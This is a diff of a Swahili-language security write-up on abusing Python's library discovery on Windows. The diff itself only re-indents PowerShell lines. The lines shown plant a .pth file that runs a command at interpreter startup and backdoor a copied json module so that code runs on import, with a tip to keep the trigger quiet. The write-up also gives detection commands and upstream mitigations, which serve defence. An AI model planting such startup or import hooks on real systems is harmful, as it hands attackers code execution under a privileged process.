@@ -51,7 +51,7 @@ robocopy /E "$pythonDir\Lib" "$root\Lib" | Out-Null
 robocopy /E "$pythonDir\DLLs" "$root\Lib" | Out-Null
 New-Item "$root\Lib\site-packages" -ItemType Directory -Force | Out-Null
 'import subprocess;subprocess.run(["cmd.exe","/c","whoami > %TEMP%\\py-landmark.txt"],shell=False)' |
-Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
+  Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
 New-Item "$root\Modules" -ItemType Directory -Force | Out-Null
 New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 ```
@@ -62,7 +62,7 @@ Wakati wa uanzishaji wa kawaida wa site, Python huchakata faili za `.pth` katika
 Utekelezaji wakati wa uanzishaji si wa lazima. Baada ya kuunda upya mti halali wa library, weka backdoor kwenye module ambayo script yenye privileged hu-import kwa kutabirika. Kwa mfano, kuongeza code kwenye `Lib\json\__init__.py` iliyopandikizwa hutekelezwa victim anapo-import `json`; kuchagua module ya kuaminika lakini ambayo hai-importwi kwa wote kunaweza kufanya trigger isiwe na kelele nyingi.<sup>[[1]](#references)</sup>
 ```powershell
 'open(r"C:\Windows\Temp\json-import-token.txt","w").write(__import__("subprocess").check_output(["whoami"]).decode())' |
-Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
+  Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
 ```
 Toleo hili bado hurithi token ya mchakato wa importing, lakini linategemea application inayolengwa ku-import module iliyorekebishwa. Hifadhi tabia ya awali ya module unapojaribu software halisi, la sivyo import inaweza kushindikana kabla workflow iliyokusudiwa yenye privileged kukamilika.<sup>[[1]](#references)</sup>
 
@@ -78,9 +78,9 @@ Host pivots muhimu ni landmark na library tree zisizotarajiwa, zikifuatiwa na uz
 ```powershell
 Get-Item C:\Modules\Setup.local -ErrorAction SilentlyContinue | Format-List FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib\site-packages -Filter *.pth -ErrorAction SilentlyContinue |
-Select-Object FullName,CreationTime,LastWriteTime
+  Select-Object FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib -Recurse -File -ErrorAction SilentlyContinue |
-Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
+  Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
 ```
 Marekebisho ya upstream yanaondoa fallback ya `VPATH\Modules\Setup.local` na kufanya `pybuilddir.txt` kuwa kiashiria pekee cha build-tree. Pendelea build iliyorekebishwa au installation ya kila mtumiaji inayosimamiwa na current Python install manager. Pale ambapo upgrading haiwezekani kwa muda, linda ancestor iliyotatuliwa na uunde `Modules` mapema kwa ACLs zenye vizuizi; faili za `._pth` zinazodhibitiwa au `PYTHONHOME` pia zinaweza kubadilisha discovery, lakini zinahitaji testing ya application compatibility.<sup>[[1]](#references)[[2]](#references)[[3]](#references)</sup>
 
